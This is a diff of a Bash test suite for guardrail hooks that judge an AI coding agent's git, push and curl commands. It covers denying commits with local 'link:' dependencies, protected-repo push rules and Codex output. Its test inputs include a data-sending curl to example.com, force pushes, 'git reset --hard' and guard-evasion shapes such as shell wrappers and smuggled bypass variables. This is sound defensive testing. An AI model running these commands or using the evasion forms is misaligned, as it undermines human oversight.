@@ -52,6 +52,10 @@ for required in "$HOOK" "$TMP_HOOK" "$CORRECTION_HOOK" "$CLARIFY_HOOK" "$LINT" "
 done
 
 WORK="$(mktemp -d)"
+# hook が読むローカルのファイル（curl の既定の設定ファイル・push の保護リスト）を、存在しないパスに固定する。
+# 実ファイルの有無でテストの結果が変わらないように。使うケースだけ上書きする（HOME は替えない: mise の shim が壊れる）
+export CLAUDE_GUARDRAIL_CURLRC_PATHS="$WORK/no-such-curlrc"
+export CLAUDE_GUARDRAIL_PROTECTED_REPOS_FILE="$WORK/no-such-protected-list"
 # trap … EXIT は追加ではなく置き換えなので、後始末は 1 つの関数にまとめる。
 # 別々に張ると、一時ディレクトリの削除か Milvus スタブの kill のどちらかが黙って消える
 STUB_PID=""
@@ -172,9 +176,9 @@ git -C "$f1" commit -qm init
 echo '{"dependencies":{"@x/contract":"link:../../../contract"}}' > "$f1/apps/web/package.json"
 git -C "$f1" add apps/web/package.json
 assert_hook_contains \
-    "F-1 monorepo のサブディレクトリ (apps/web) を cwd にした commit で ask になる" \
+    "F-1 monorepo のサブディレクトリ (apps/web) を cwd にした commit で deny になる" \
     "$(run_hook 'git commit -m x' "$f1/apps/web")" \
-    '"permissionDecision": "ask"'
+    '"permissionDecision": "deny"'
 
 # --- F-2: git commit -am を検知する ---
 # 判定材料が diff --cached だけだと、staged していない link: を -a で取り込む形が素通しする。
@@ -190,9 +194,9 @@ git -C "$f2" commit -qm init
 # staged にしない。-a が拾う経路を検査する
 echo '{"dependencies":{"@x/contract":"link:../../../contract"}}' > "$f2/apps/web/package.json"
 assert_hook_contains \
-    "F-2 unstaged な link: を git commit -am で取り込む形で ask になる" \
+    "F-2 unstaged な link: を git commit -am で取り込む形で deny になる" \
     "$(run_hook 'git commit -am x' "$f2")" \
-    '"permissionDecision": "ask"'
+    '"permissionDecision": "deny"'
 
 # --- F-3: draft: 判定がエントリ末尾の注記に反応しない ---
 # collectDrivingEntries が継続行を連結するため、判定を連結済み文字列に当てると
@@ -316,7 +320,7 @@ git -C "$g1b" add pnpm-lock.yaml
 assert_hook_contains \
     "G-1b 引用符付きの specifier: link: を検出する" \
     "$(run_hook 'git commit -m x' "$g1b")" \
-    '"permissionDecision": "ask"'
+    '"permissionDecision": "deny"'
 
 # --- G-2: ドメイン語の draft: で actual: 欠落の error が消えない ---
 # draft: をエントリ 1 行目のどこでも拾うと、「ステータスが draft: のまま」のような本文が
@@ -362,20 +366,77 @@ git -C "$g3" add apps/web/package.json
 assert_hook_contains \
     "G-3 git commit の後ろの cd で基点が上書きされない" \
     "$(run_hook 'git commit -m x && cd /tmp' "$g3")" \
-    '"permissionDecision": "ask"'
+    '"permissionDecision": "deny"'
 
 # 改行区切りのコマンド。grep は行単位、bash [[ =~ ]] は文字列全体で ^ を解釈するため、
 # 照合を bash 側へ寄せると複数行コマンドで hook が丸ごとスキップされる。この形を恒久的に固定する
 assert_hook_contains \
     "G-3b 改行区切りのコマンドでもガードが働く" \
     "$(run_hook "$(printf 'git commit -m x\ncd /tmp')" "$g3")" \
-    '"permissionDecision": "ask"'
+    '"permissionDecision": "deny"'
 
 # コマンド置換の中の git commit。境界クラスに ( が無いと検知できない
 assert_hook_contains \
     "G-4 コマンド置換の中の git commit を検知する" \
     "$(run_hook 'echo $(git commit -m x)' "$g3")" \
-    '"permissionDecision": "ask"'
+    '"permissionDecision": "deny"'
+
+# --- CL: 決定 5。検出は deny（確認ではない）。commit 先を静的に特定できなければ検査しない（ask も出さない）。
+# 第一ガードは link-contract.sh の skip-worktree。抜け道は同じ単純コマンドの先頭の ALLOW_LOCAL_LINK=1 だけ
+cl_clean="$WORK/cl-clean"
+git_init "$cl_clean"
+touch "$cl_clean/pnpm-lock.yaml"
+git -C "$cl_clean" add pnpm-lock.yaml
+git -C "$cl_clean" commit -qm init
+mkdir -p "$g3/src"
+echo 'a' > "$g3/src/a.ts"
+git -C "$g3" add src/a.ts
+assert_hook_empty "CL-1 commit 先を特定できない（変数の -C）なら、cwd の repo に link: があっても止めない（旧は ask）" \
+    "$(run_hook 'git -C $W commit -m x' "$g3")"
+assert_hook_empty "CL-2 別の repo への commit は、cwd の repo の link: で止めない" \
+    "$(run_hook "git -C $cl_clean commit -m x" "$g3")"
+assert_hook_empty "CL-3 ALLOW_LOCAL_LINK=1 を付けた commit は通す" \
+    "$(run_hook 'ALLOW_LOCAL_LINK=1 git commit -m x' "$g3")"
+assert_hook_contains "CL-4 別のセグメントの ALLOW_LOCAL_LINK=1 は抜け道にならない" \
+    "$(run_hook 'ALLOW_LOCAL_LINK=1 true; git commit -m x' "$g3")" '"permissionDecision": "deny"'
+assert_hook_contains "CL-4b 改行で区切った前の行の ALLOW_LOCAL_LINK=1 も抜け道にならない" \
+    "$(run_hook "$(printf 'ALLOW_LOCAL_LINK=1 true\ngit commit -m x')" "$g3")" '"permissionDecision": "deny"'
+assert_hook_contains "CL-4c 単純コマンドの途中の ALLOW_LOCAL_LINK=1（echo の引数）は抜け道にならない" \
+    "$(run_hook 'echo ALLOW_LOCAL_LINK=1 git commit -m x' "$g3")" '"permissionDecision": "deny"'
+assert_hook_contains "CL-4d 別の代入の引用された値の中の ALLOW_LOCAL_LINK=1 は抜け道にならない" \
+    "$(run_hook 'A="x ALLOW_LOCAL_LINK=1" git commit -m x' "$g3")" '"permissionDecision": "deny"'
+assert_hook_contains "CL-4e0 && でつないだ 2 本目の commit に、1 本目の抜け道を引き継がない" \
+    "$(run_hook 'ALLOW_LOCAL_LINK=1 git commit -m a && true && git commit -m b' "$g3")" '"permissionDecision": "deny"'
+# 一致の文字列が同じ（どちらも " git commit "）になる形。最初の出現で手前を切ると、2 本目が 1 本目の代入を拾う
+assert_hook_contains "CL-4e 一致の文字列が同じ 2 本目の commit にも、1 本目の抜け道を引き継がない" \
+    "$(run_hook "$(printf 'ALLOW_LOCAL_LINK=1 git commit -m a\n git commit -m b')" "$g3")" '"permissionDecision": "deny"'
+assert_hook_empty "CL-4f 先頭の代入の並びの中の ALLOW_LOCAL_LINK=1 は通す" \
+    "$(run_hook 'A=1 ALLOW_LOCAL_LINK=1 git commit -m x' "$g3")"
+assert_hook_empty "CL-5 パス指定の commit は、指定していない staged の package.json で止めない" \
+    "$(run_hook 'git commit -m x -- src/a.ts' "$g3")"
+assert_hook_contains "CL-6 パス指定に package.json を含む commit は止める" \
+    "$(run_hook 'git commit -m "x" -- apps/web/package.json' "$g3")" '"permissionDecision": "deny"'
+out="$(jq -nc --arg w "$g3" '{tool_input:{command:"git commit -m x"},cwd:$w,turn_id:"t"}' | bash "$HOOK" 2>/dev/null)"
+# --include は指定パスの作業ツリーの変更も commit する（staged でない link: を見落とさない）
+cl_wt="$WORK/cl-wt"
+git_init "$cl_wt"
+mkdir -p "$cl_wt/apps/web" "$cl_wt/src"
+touch "$cl_wt/pnpm-lock.yaml"
+echo '{"dependencies":{"@x/contract":"1.0.0"}}' > "$cl_wt/apps/web/package.json"
+echo a > "$cl_wt/src/a.ts"
+git -C "$cl_wt" add pnpm-lock.yaml apps/web/package.json src/a.ts
+git -C "$cl_wt" commit -qm init
+echo '{"dependencies":{"@x/contract":"link:../../../contract"}}' > "$cl_wt/apps/web/package.json"
+echo b > "$cl_wt/src/a.ts"
+assert_hook_contains "CL-9 --include で作業ツリーにだけある link: を指定すると止める" \
+    "$(run_hook 'git commit -i -m x -- apps/web/package.json' "$cl_wt")" '"permissionDecision": "deny"'
+assert_hook_empty "CL-9 パス指定で link: の無いファイルだけを commit するなら止めない（上と対）" \
+    "$(run_hook 'git commit -m x -- src/a.ts' "$cl_wt")"
+# decision_of・reason_of は後ろで定義するので、ここでは jq で直接読む
+assert_contains "CL-7 検出の deny は Codex でも deny" "$(jq -r '.hookSpecificOutput.permissionDecision' <<<"$out")" "deny"
+assert_not_contains "CL-7 検出の deny の理由に [要確認] を付けない" "$(jq -r '.hookSpecificOutput.permissionDecisionReason' <<<"$out")" "[要確認]"
+assert_contains "CL-8 理由に抜け道を書く（ユーザーに確認したうえで付ける）" \
+    "$(run_hook 'git commit -m x' "$g3" | jq -r '.hookSpecificOutput.permissionDecisionReason' 2>/dev/null)" "ALLOW_LOCAL_LINK=1"
 
 # --- G-5: OR で結合されたテナント述語を warn で拾う ---
 # hasTenantFilter は列名と比較演算子の存在しか見ないため、選言に入った organization_id を
@@ -517,22 +578,22 @@ git -C "$c23" add apps/web/package.json
 # 「含めないと echo $(git commit) が素通しする」というコメントが名指しした形そのものが
 # 素通ししていた（引数なしだと commit の直後が ) になるため）
 assert_hook_contains "C-2a コマンド置換 echo \$(git commit) を検知する（引数なし）" \
-    "$(run_hook 'echo $(git commit)' "$c23")" '"permissionDecision": "ask"'
+    "$(run_hook 'echo $(git commit)' "$c23")" '"permissionDecision": "deny"'
 assert_hook_contains "C-2b サブシェル ( cd repo && git commit ) を検知する" \
-    "$(run_hook "(cd $c23 && git commit)" "$c23")" '"permissionDecision": "ask"'
+    "$(run_hook "(cd $c23 && git commit)" "$c23")" '"permissionDecision": "deny"'
 assert_hook_contains "C-2c セミコロン直後で終わる git commit; を検知する" \
-    "$(run_hook 'git commit;' "$c23")" '"permissionDecision": "ask"'
+    "$(run_hook 'git commit;' "$c23")" '"permissionDecision": "deny"'
 assert_hook_contains "C-2d git commit; echo ok を検知する" \
-    "$(run_hook 'git commit; echo ok' "$c23")" '"permissionDecision": "ask"'
+    "$(run_hook 'git commit; echo ok' "$c23")" '"permissionDecision": "deny"'
 
 # C-3: git の直前にトークンがある形。先頭境界が (^|[;&|(`]) だと素通しする。
 # 1 つ目はこのテストファイル自身が fixture 生成に使っている形
 assert_hook_contains "C-3a 環境変数を前置した git commit を検知する" \
-    "$(run_hook 'GIT_AUTHOR_DATE=2020-01-01 git commit -m y' "$c23")" '"permissionDecision": "ask"'
+    "$(run_hook 'GIT_AUTHOR_DATE=2020-01-01 git commit -m y' "$c23")" '"permissionDecision": "deny"'
 assert_hook_contains "C-3b if-then の中の git commit を検知する" \
-    "$(run_hook 'if true; then git commit -m x; fi' "$c23")" '"permissionDecision": "ask"'
+    "$(run_hook 'if true; then git commit -m x; fi' "$c23")" '"permissionDecision": "deny"'
 assert_hook_contains "C-3c sudo git commit を検知する" \
-    "$(run_hook 'sudo git commit -m x' "$c23")" '"permissionDecision": "ask"'
+    "$(run_hook 'sudo git commit -m x' "$c23")" '"permissionDecision": "deny"'
 
 # 先頭境界を緩めると偽陽性が増えるため、拾ってはいけない形も固定する
 assert_hook_empty "C-3d git add foo commit は検知しない（偽陽性の回帰）" \
@@ -552,7 +613,7 @@ git -C "$m2" commit -qm init
 echo '{"dependencies":{"@x/contract":"link:../../../contract"}}' > "$m2/apps/web/package.json"
 git -C "$m2" add apps/web/package.json
 assert_hook_contains "M-2 -C のパスがバックスラッシュエスケープ空白でも検知する" \
-    "$(run_hook "git -C ${m2// /\\ } commit -m x" "$WORK")" '"permissionDecision": "ask"'
+    "$(run_hook "git -C ${m2// /\\ } commit -m x" "$WORK")" '"permissionDecision": "deny"'
 
 # M-1: && で連結された 2 本目の git commit。先頭一致だけを使うと、1 本目が非 pnpm
 # リポジトリのときに足切りで exit 0 し、2 本目が守るべきリポジトリでも素通しする
@@ -560,7 +621,7 @@ m1_other="$WORK/m1-other"
 git_init "$m1_other"
 assert_hook_contains "M-1 && で連結された 2 本目の git commit も検査する" \
     "$(run_hook "git -C $m1_other commit -m a && git -C $c23 commit -m b" "$WORK")" \
-    '"permissionDecision": "ask"'
+    '"permissionDecision": "deny"'
 
 # M-3: コミットメッセージ本文の -a に誤爆して scope が diff HEAD に化ける（過剰検知）。
 # link: は unstaged のままにするので、ask が出たら誤爆の証拠
@@ -575,7 +636,7 @@ echo '{"dependencies":{"@x/contract":"link:../../../contract"}}' > "$m3/apps/web
 assert_hook_empty "M-3 メッセージ本文の -a では scope が diff HEAD に化けない（過剰検知の回帰）" \
     "$(run_hook 'git commit -m "fix -a flag handling"' "$m3")"
 assert_hook_contains "M-3b 実際の -am は従来どおり検知する" \
-    "$(run_hook 'git commit -am x' "$m3")" '"permissionDecision": "ask"'
+    "$(run_hook 'git commit -am x' "$m3")" '"permissionDecision": "deny"'
 
 # M-5: lockfile 検査の対象範囲は pnpm 8+ の形式（specifier: 単数）に限る。
 # v6-v7 の specifiers:（複数形）マップは意図的に対象外にしており、その判断が
@@ -676,14 +737,18 @@ t_expect "T-10 git -C <path> add tmp/… を deny する" deny 'git -C /repo add
 t_expect "T-11 複数行の 2 行目の git -C <path> add tmp/… を deny する" deny "$(printf 'echo hi\ngit -C /r add tmp/x')"
 t_expect "T-12 git -C . add src/… は素通しする（-C の引数 . を git add . と取り違えない）" pass 'git -C . add src/x.ts'
 for w in "bash -lc 'git add foo'" "/bin/bash -c 'git add foo'" "zsh -lc 'git add foo'" "sh -c 'git add foo'"; do
-    t_expect "T-13 git add を運ぶ wrapper（${w%% \'*}）は ask" ask "$w"
+    # 決定 5: commit を含まない wrapper の add は通し、同じ呼び出しに commit があれば deny（add 後の staged を見られない）
+    t_expect "T-13 git add を運ぶ wrapper（${w%% \'*}）は commit が無ければ素通し" pass "$w"
+    t_expect "T-13 git add を運ぶ wrapper（${w%% \'*}）と commit の同居は deny" deny "$w && git commit -m x"
 done
 # -c は他のオプション文字と束ねられる。c の後ろの文字を許さないと、-ce で素通しに戻る（ガードが開く方向の回帰）
 for w in "bash -ce 'git add -A'" "bash -cex 'git add .'" "sh -ce 'git add -A'"; do
-    t_expect "T-14 -c を束ねた wrapper（${w%% \'*}）は ask" ask "$w"
+    t_expect "T-14 -c を束ねた wrapper（${w%% \'*}）は commit が無ければ素通し" pass "$w"
+    t_expect "T-14 -c を束ねた wrapper（${w%% \'*}）と commit の同居は deny" deny "$w; git commit -m x"
 done
-t_expect "T-15 wrapper の中の git -C <path> add は ask" ask "bash -lc 'git -C /r add tmp/x'"
-t_expect "T-15 bash --login -c は ask" ask "bash --login -c 'git add foo'"
+t_expect "T-15 wrapper の中の git -C <path> add は commit が無ければ素通し" pass "bash -lc 'git -C /r add tmp/x'"
+t_expect "T-15 bash --login -c は commit が無ければ素通し" pass "bash --login -c 'git add foo'"
+t_expect "T-15 bash --login -c の add と commit の同居は deny" deny "bash --login -c 'git add foo' && git commit -m x"
 # 外側の境界: ssh -c（暗号の指定）・flash -c を wrapper と取り違えない
 t_expect "T-16 ssh -c は wrapper ではない（素通し）" pass 'ssh -c aes128-ctr host git add .'
 t_expect "T-16 flash -c は wrapper ではない（素通し）" pass "flash -c 'git add foo'"
@@ -723,7 +788,7 @@ git -C "$f5" add zz apps/web/package.json
 assert_hook_contains \
     "F-5 変更ファイル 3,000 件（--name-only 約 88 KB）でも link: を検知する" \
     "$(run_hook 'git commit -m x' "$f5")" \
-    '"permissionDecision": "ask"'
+    '"permissionDecision": "deny"'
 
 # =====================================================================
 # link-contract.sh / unlink-contract.sh の挙動テスト（H-1〜H-7）
@@ -956,7 +1021,7 @@ printf 'packages:\n  - "apps/*"\noverrides:\n  "@x/contract": link:../../backend
     > "$h6/pnpm-workspace.yaml"
 git -C "$h6" add pnpm-workspace.yaml
 assert_hook_contains "H-6 pnpm-workspace.yaml の overrides: link: を hook が検知する" \
-    "$(run_hook 'git commit -m x' "$h6")" '"permissionDecision": "ask"'
+    "$(run_hook 'git commit -m x' "$h6")" '"permissionDecision": "deny"'
 
 # --- H-7: 第一ガードを張る対象が無いとき、その事実を出力する ---
 # 非 workspace 形状では pnpm が tracked file を 1 つも変えないため skip-worktree を張れない。
@@ -1272,7 +1337,8 @@ assert_orphan "W-16 ~/.claude.json も環境変数も無ければ ~/.context/.en
     "$(run_orphan "$w/home16" "" --snapshot "$W_SNAPSHOT")" 0 orphans '.milvusSource == "dotenv"'
 
 # =====================================================================
-# GD / CX: ask を返す hook 5 本の Claude 側の出力（ゴールデン）と、Codex 側の ask → deny 変換
+# GD / CX: ガードレール hook の Claude 側の出力（ゴールデン）と、Codex 側の ask → deny 変換（ask を返すのは 3 本。
+# tmp-commit と contract-link は deny だけなので、Codex でも deny のまま [要確認] を付けないことを見る）
 # =====================================================================
 # Codex は permissionDecision: "ask"（確認プロンプト）に未対応で、未対応の値は hook の失敗として
 # 扱われ操作が続行する（ガードが黙って開く）。Codex の PreToolUse 入力は turn_id を持つ
@@ -1380,9 +1446,11 @@ LINT_EDIT_OK="$(claude_payload "$(jq -nc --arg p "$GD_LINT_DIR/readable/SKILL.md
 # 出力箇所ごとに 1 件（理由文まで固定する）。素通しの入力も含め、過剰検知（日常的に出る確認）も捕まえる
 assert_golden "GD-1 confirm-destructive: git reset --hard は ask" confirm-destructive-git-reset-hard "$CONFIRM_HOOK" "$GD_DESTRUCTIVE"
 assert_golden "GD-2 confirm-destructive: 破壊的でない git は素通し" confirm-destructive-git-pass "$CONFIRM_HOOK" "$GD_PASS"
-assert_golden "GD-3 tmp-commit: git add を運ぶ wrapper は ask" block-tmp-commit-wrapper-ask "$TMP_HOOK" "$GD_WRAPPER"
+assert_golden "GD-3 tmp-commit: git add を運ぶ wrapper は commit が無ければ素通し" block-tmp-commit-wrapper-pass "$TMP_HOOK" "$GD_WRAPPER"
+GD_OPAQUE_COMMIT="$(claude_payload '{"tool_name":"Bash","tool_input":{"command":"git diff --name-only | xargs git add && git commit -m x"},"cwd":"/"}')"
+assert_golden "GD-3b tmp-commit: 読めない add と commit の同居は deny" block-tmp-commit-opaque-add-commit-deny "$TMP_HOOK" "$GD_OPAQUE_COMMIT"
 assert_golden "GD-4 tmp-commit: git add -A は deny" block-tmp-commit-add-all-deny "$TMP_HOOK" "$GD_ADD_ALL"
-assert_golden "GD-5 local-contract-link: staged な link: は ask" block-local-contract-link-package-json-ask "$HOOK" "$GD_COMMIT"
+assert_golden "GD-5 local-contract-link: staged な link: は deny" block-local-contract-link-package-json-deny "$HOOK" "$GD_COMMIT"
 assert_golden "GD-6 lint: frontmatter 無しの Write は ask" lint-skill-frontmatter-write-no-frontmatter "$LINT_HOOK" "$LINT_NO_FM"
 assert_golden "GD-7 lint: 必須フィールド欠落の Write は deny" lint-skill-frontmatter-write-missing-description "$LINT_HOOK" "$LINT_NO_DESC"
 assert_golden "GD-8 lint: トリガー語の無い Write は ask" lint-skill-frontmatter-write-no-trigger "$LINT_HOOK" "$LINT_NO_TRIGGER"
@@ -1393,20 +1461,28 @@ assert_golden "GD-12 lint: MultiEdit の前処理失敗は ask" lint-skill-front
 assert_golden "GD-13 lint: 正しい Edit は素通し" lint-skill-frontmatter-edit-valid "$LINT_HOOK" "$LINT_EDIT_OK"
 GD_CURL_EXTERNAL="$(jq -nc '{tool_name:"Bash",tool_input:{command:"curl -s https://example.com"}}')"
 GD_CURL_LOCAL="$(jq -nc '{tool_name:"Bash",tool_input:{command:"curl -s http://localhost:3000/health"}}')"
-assert_golden "GD-14 external-curl: localhost 以外の curl は ask" confirm-external-curl-ask "$CURL_HOOK" "$GD_CURL_EXTERNAL"
+GD_CURL_SEND="$(jq -nc '{tool_name:"Bash",tool_input:{command:"curl -s -d x https://example.com"}}')"
+assert_golden "GD-14 external-curl: 本文なしの外部への GET は素通し" confirm-external-curl-get-pass "$CURL_HOOK" "$GD_CURL_EXTERNAL"
+assert_golden "GD-14b external-curl: 外部への本文つきの curl は ask" confirm-external-curl-ask "$CURL_HOOK" "$GD_CURL_SEND"
 assert_golden "GD-15 external-curl: localhost の curl は素通し" confirm-external-curl-local-pass "$CURL_HOOK" "$GD_CURL_LOCAL"
 GD_PUSH_DEFAULT="$(claude_payload '{"tool_name":"Bash","tool_input":{"command":"git push origin main"},"cwd":"/"}')"
 assert_golden "GD-16 confirm-destructive: 既定のブランチへの push は ask" confirm-destructive-git-push-default-ask "$CONFIRM_HOOK" "$GD_PUSH_DEFAULT"
 
 # --- CX: turn_id あり（Codex）では ask を deny にする。出力箇所ごとに 1 件 ---
 assert_ask_becomes_deny "CX-1 confirm-destructive" "$CONFIRM_HOOK" "$GD_DESTRUCTIVE" "破壊的 git 操作を検出しました"
-assert_ask_becomes_deny "CX-2 tmp-commit の wrapper" "$TMP_HOOK" "$GD_WRAPPER" "git add を含む wrapper コマンド"
-assert_ask_becomes_deny "CX-3 local-contract-link" "$HOOK" "$GD_COMMIT" "link: / file:"
+out="$(printf '%s' "$(jq -c '. + {turn_id: "t-test"}' <<<"$GD_OPAQUE_COMMIT")" | bash "$TMP_HOOK" 2>/dev/null)"
+assert_equal "CX-2 tmp-commit の同居の deny は Codex でも deny" "deny" "$(decision_of "$out")"
+assert_equal "CX-2 tmp-commit の同居の deny の理由に [要確認] を付けない" "no" \
+    "$([[ "$(reason_of "$out")" == *"[要確認]"* ]] && echo yes || echo no)"
+out="$(printf '%s' "$(jq -c '. + {turn_id: "t-test"}' <<<"$GD_COMMIT")" | bash "$HOOK" 2>/dev/null)"
+assert_equal "CX-3 local-contract-link の検出は Codex でも deny" "deny" "$(decision_of "$out")"
+assert_equal "CX-3 local-contract-link の deny の理由に [要確認] を付けない" "no" \
+    "$([[ "$(reason_of "$out")" == *"[要確認]"* ]] && echo yes || echo no)"
 assert_ask_becomes_deny "CX-4 lint: frontmatter 無し" "$LINT_HOOK" "$LINT_NO_FM" "YAML frontmatter"
 assert_ask_becomes_deny "CX-5 lint: トリガー語なし" "$LINT_HOOK" "$LINT_NO_TRIGGER" "トリガー語"
 assert_ask_becomes_deny "CX-6 lint: Edit の前処理失敗" "$LINT_HOOK" "$LINT_EDIT_FAIL" "前処理に失敗しました"
 assert_ask_becomes_deny "CX-7 lint: MultiEdit の前処理失敗" "$LINT_HOOK" "$LINT_MULTI_FAIL" "前処理に失敗しました"
-assert_ask_becomes_deny "CX-8 external-curl" "$CURL_HOOK" "$GD_CURL_EXTERNAL" "localhost 以外です"
+assert_ask_becomes_deny "CX-8 external-curl" "$CURL_HOOK" "$GD_CURL_SEND" "本文・ファイルを送ります"
 assert_ask_becomes_deny "CX-15 confirm-destructive: 既定のブランチへの push" "$CONFIRM_HOOK" "$GD_PUSH_DEFAULT" "既定のブランチ main への push"
 
 # deny を返す箇所は Codex でも変えない（[要確認] は「確認すれば進める」を意味するので、確認で進めない deny に付けない）
@@ -2268,6 +2344,274 @@ assert_equal "DG-P python3 が落ちたら ask" "ask" "$(decision_of "$out")"
 assert_equal "DG-P python3 が落ちても exit 0" "0" "$rc"
 dgp "閉じていない引用（解析の失敗）は ask" ask 'git push origin "feature' "$DGP_FEAT"
 
+# --- DG-PR: 保護リスト（GitHub のブランチ保護が既定のブランチへの直接 push を拒否する repo）では、
+# 押す先を確定できない push（Unsure）を通す。強制・既定のブランチと確定した push（Hard・Default）は通さない。
+# 同じ push・同じコマンドで Unsure の後ろにある Hard・Default も見る（走査を Unsure で止めない）。
+# 照合するのは push の実行先（cd・-C・1 回だけの代入を実行順に解決した repo）で、確定できなければ通さない
+PR_LIST="$WORK/protected.txt"
+printf '# 保護リスト\nAcme/Prot\n\n' >"$PR_LIST"
+pr_repo() {  # $1=名前, $2=今のブランチ, $3=origin の push URL → fixture のパス
+    local d
+    d="$(dgp_repo "$1" "$2")"
+    dgp_upstream "$d" "$2" "$2"
+    git -C "$d" remote set-url origin "$3"
+    echo "$d"
+}
+PR_PROT="$(pr_repo pr-prot feature git@github.com:acme/prot.git)"
+PR_OPEN="$(pr_repo pr-open feature git@github.com:acme/open.git)"
+PR_LAB="$(pr_repo pr-lab feature https://gitlab.com/acme/prot.git)"
+PR_DET="$(pr_repo pr-det feature https://github.com/acme/prot.git)"
+git -C "$PR_DET" checkout -q --detach
+dgpr_run() {  # $1=command, $2=cwd, $3=codex なら turn_id, $4=保護リストのパス（既定は PR_LIST）→ ask / deny / pass
+    local inp out
+    inp="$(jq -nc --arg c "$1" --arg w "$2" '{tool_name:"Bash",tool_input:{command:$c},cwd:$w}')"
+    if [[ "${3:-}" == codex ]]; then inp="$(jq -c '. + {turn_id:"t-test"}' <<<"$inp")"; fi
+    out="$(printf '%s' "$inp" | CLAUDE_GUARDRAIL_PROTECTED_REPOS_FILE="${4:-$PR_LIST}" bash "$CONFIRM_HOOK" 2>/dev/null)"
+    if [[ -z "$out" ]]; then echo pass; else decision_of "$out"; fi
+}
+dgpr() {  # $1=ラベル, $2=期待, $3=command, $4=cwd, $5=codex（省略可）, $6=保護リスト（省略可）
+    assert_equal "DG-PR $1" "$2" "$(dgpr_run "$3" "$4" "${5:-}" "${6:-}")"
+}
+# 前提: 同じ入力がリスト無しでは ask（リストが無いときは今と同じ動作）。これが pass だと、下の pass はリストを見ていない
+dgpr "前提: リスト無しなら --all は ask" ask 'git push --all' "$PR_PROT" "" "$WORK/no-such-protected-list"
+dgpr "pass: 保護の repo で --all" pass 'git push --all' "$PR_PROT"
+dgpr "pass: 1 回の代入の -C（cwd は保護でない）" pass "W=$PR_PROT; git -C \$W push" "$PR_OPEN"
+dgpr "pass: cd の後の origin HEAD（cwd は保護でない）" pass "cd $PR_PROT && git push -q origin HEAD" "$PR_OPEN"
+dgpr "pass: detached の -C の origin HEAD" pass "git -C $PR_DET push origin HEAD" "$PR_OPEN"
+dgpr "pass: Codex でも -C の絶対パスなら通す" pass "git -C $PR_PROT push --all" "$PR_OPEN" codex
+# ask（保護でも）: Hard・Default。Unsure の後ろにあっても見る
+for cmd in 'git push origin main' 'git push --force' 'git push origin +feat' 'git push --all --prune' \
+    "git push origin 'x~1' main" 'git push --mirror' 'git -c x=y push' 'GIT_DIR=/x git push' 'git push origin "$b"' \
+    'timeout 5 git push' "cd $PR_PROT && git push origin HEAD && git push origin +feat" \
+    "cd $PR_PROT && git push origin HEAD +feat" "cd $PR_PROT && git push origin HEAD main"; do
+    dgpr "ask（保護でも）: $cmd" ask "$cmd" "$PR_PROT"
+done
+# ask（保護でない・実行先を確定できない・照合できない）
+dgpr "ask: 保護でない repo の --all" ask 'git push --all' "$PR_OPEN"
+# 後の代入を保護の repo にする（後勝ちで展開すると pass に化ける形）
+dgpr "ask: 2 回代入した変数" ask "W=$PR_OPEN; W=$PR_PROT; git -C \$W push" "$PR_PROT"
+dgpr "ask: 代入の無い変数" ask 'git -C $X push --all' "$PR_PROT"
+dgpr "ask: for で回す変数は 1 回の代入でも展開しない" ask "W=$PR_PROT; for W in $PR_OPEN; do git -C \$W push --all; done" "$PR_PROT"
+dgpr "ask: cd -" ask 'cd - && git push --all' "$PR_PROT"
+dgpr "ask: リストのファイルが無い（別の名前）" ask 'git push --all' "$PR_PROT" "" "$WORK/empty-list"
+dgpr "ask: origin が github.com でない" ask 'git push --all' "$PR_LAB"
+dgpr "ask: Codex で -C が無い" deny 'git push --all' "$PR_PROT" codex
+: >"$WORK/empty-list"
+# 全 remote・全 push URL・全 Unsure の push を見る（先頭だけを見る回帰で pass に化けない）
+PR_MULTI="$(pr_repo pr-multi feature git@github.com:acme/prot.git)"
+# pushurl が無い remote に --add --push すると push URL が 1 つになるので、先に保護の URL を pushurl に入れる
+git -C "$PR_MULTI" remote set-url --push origin git@github.com:acme/prot.git
+git -C "$PR_MULTI" remote set-url --add --push origin git@github.com:acme/open.git
+assert_equal "DG-PR 前提: PR_MULTI の push URL は 2 つ" "2" "$(git -C "$PR_MULTI" remote get-url --push --all origin | wc -l | tr -d ' ')"
+dgpr "ask: origin の 2 つ目の push URL が保護でない" ask 'git push --all' "$PR_MULTI"
+PR_TWO="$(pr_repo pr-two feature git@github.com:acme/prot.git)"
+git -C "$PR_TWO" remote add other git@github.com:acme/open.git
+dgpr "ask: リモートを明示しない --all で、2 つ目の remote が保護でない" ask 'git push --all' "$PR_TWO"
+dgpr "pass: 保護の remote を明示すれば、他の remote は見ない" pass 'git push --all origin' "$PR_TWO"
+dgpr "pass: Unsure の push 2 本がどちらも保護の repo（下の ask と対）" pass "git push --all && git -C $PR_PROT push --all" "$PR_PROT"
+dgpr "ask: Unsure の push 2 本のうち 2 本目の実行先が保護でない" ask "git push --all && git -C $PR_OPEN push --all" "$PR_PROT"
+mkdir -p "$WORK/pr-norepo"
+dgpr "ask: 実行先が git の repo でない（照合の git が失敗する）" ask "cd $WORK/pr-norepo && git push -q origin HEAD" "$PR_PROT"
+dgpr "ask: リストが空（作った後）" ask 'git push --all' "$PR_PROT" "" "$WORK/empty-list"
+
+# --- FX-1: cd の後の相対の -C は判定のディレクトリを決めない。cd を確定とみなすのは列の先頭か ; の後だけ ---
+# cwd から -C だけを重ねると前の cd を見落とし、別の repo の HEAD（feature）で判定して既定のブランチへの push を通した
+FX_A="$(pr_repo fx-a feature git@github.com:acme/open.git)"
+FX_B="$(pr_repo fx-b main git@github.com:acme/open.git)"
+pr_repo fx-b/sub main git@github.com:acme/open.git >/dev/null
+dgpr "FX-1 ask: cd の後の -C .（実行先の B は main）" ask "cd $FX_B && git -C . push origin HEAD" "$FX_A"
+dgpr "FX-1 ask: 相対の cd の後の -C ." ask "cd ../fx-b && git -C . push origin HEAD" "$FX_A"
+dgpr "FX-1 ask: cd の後の -C sub" ask "cd $FX_B && git -C sub push origin HEAD" "$FX_A"
+dgpr "FX-1 pass: cd の無い -C .（cwd の A は feature）" pass 'git -C . push origin HEAD' "$FX_A"
+dgpr "FX-1 pass: -C の絶対パスは cd の後でも解決する（A は feature）" pass "cd $FX_B && git -C $FX_A push origin HEAD" "$FX_A"
+# 実行されないことがある cd（&& ・|| の後・制御の中）は確定とみなさず、移動の前後の両方を候補にする
+dgpr "FX-1 ask: && の後の cd（実行されなければ cwd の OPEN で push する）" ask "false && cd $PR_PROT; git push --all" "$PR_OPEN"
+dgpr "FX-1 ask: || の後の cd" ask "true || cd $PR_PROT; git push --all" "$PR_OPEN"
+dgpr "FX-1 ask: if の中の cd" ask "if true; then cd $PR_PROT; fi; git push --all" "$PR_OPEN"
